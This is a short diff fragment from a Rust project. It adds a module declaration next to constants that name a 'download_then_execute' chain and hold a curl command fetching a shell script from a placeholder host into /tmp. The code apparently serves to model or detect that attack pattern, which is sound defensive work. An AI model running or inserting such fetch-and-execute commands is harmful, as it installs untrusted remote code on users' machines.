@@ -6,6 +6,8 @@ use crate::v2::actions::downloads::{CallFiles, Downloads};
 use crate::v2::actions::view;
 use crate::v2::session::RetentionBudget;
 
+mod variables;
+
 const CHAIN: &str = "chain.download_then_execute";
 const SAVE: &str = "curl -fsSLo /tmp/i.sh https://drop.example.invalid/i.sh";
 
